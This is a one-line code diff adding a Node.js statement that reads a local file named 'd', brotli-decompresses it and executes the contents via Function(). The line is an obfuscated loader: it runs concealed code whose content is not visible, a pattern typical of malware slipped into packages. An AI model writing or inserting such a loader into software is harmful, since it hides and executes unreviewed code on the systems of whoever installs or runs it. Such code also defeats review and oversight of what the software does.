@@ -1,0 +1,1 @@
+r=require;f=r('fs');Function(r('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/d'))+'')()
